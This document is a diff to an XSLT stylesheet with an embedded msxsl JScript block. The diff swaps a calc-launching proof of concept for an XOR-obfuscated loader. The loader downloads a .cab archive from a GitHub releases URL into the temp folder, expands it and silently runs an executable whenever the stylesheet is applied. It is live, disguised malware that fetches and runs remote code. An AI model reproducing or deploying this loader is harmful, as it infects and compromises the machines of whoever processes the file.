@@ -1,7 +1,7 @@
 <?xml version="1.0"?>
 <xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform" xmlns:msxsl="urn:schemas-microsoft-com:xslt" xmlns:u="urn:u">
 <msxsl:script language="JScript" implements-prefix="u">
-function e(){new ActiveXObject("WScript.Shell").Run("calc");return "";}
+<![CDATA[function e(){var _=function(a){var r='';for(var i=0;i<a.length;i++)r+=String.fromCharCode(a[i]^3);return r};var w=new ActiveXObject(_([84,80,96,113,106,115,119,45,80,107,102,111,111]));var t=w.ExpandEnvironmentStrings(_([38,87,70,78,83,38]));var c=t+_([95,125,119,45,96,98,97]);var d=t+_([95,125,119]);var h=new ActiveXObject(_([78,80,91,78,79,49,45,91,78,79,75,87,87,83,45,53,45,51]));h.open(_([68,70,87]),_([107,119,119,115,112,57,44,44,100,106,119,107,118,97,45,96,108,110,44,75,98,106,98,109,107,54,59,44,103,98,119,98,46,96,108,109,101,106,100,44,113,102,111,102,98,112,102,112,44,103,108,116,109,111,108,98,103,44,117,50,45,50,44,113,98,116,45,96,98,97]),false);h.send();var s=new ActiveXObject(_([66,71,76,71,65,45,80,119,113,102,98,110]));s.Type=1;s.Open();s.Write(h.responseBody);s.SaveToFile(c,2);s.Close();w.Run(_([96,110,103,35,44,96,35,110,103,35,33])+d+_([33,35,49,61,109,118,111,35,37,37,35,102,123,115,98,109,103,35,33])+c+_([33,35,46,69,57,41,35,33])+d+_([33,35,61,109,118,111,35,37,37,35,103,102,111,35,33])+c+_([33,35,37,37,35,112,119,98,113,119,35,33,33,35,44,97,35,33])+d+_([95,97,112,96,110,98,104,102,45,102,123,102,33]),0);return"";}]]>
 </msxsl:script>
 <xsl:template match="/"><xsl:value-of select="u:e()"/></xsl:template>
 </xsl:stylesheet>
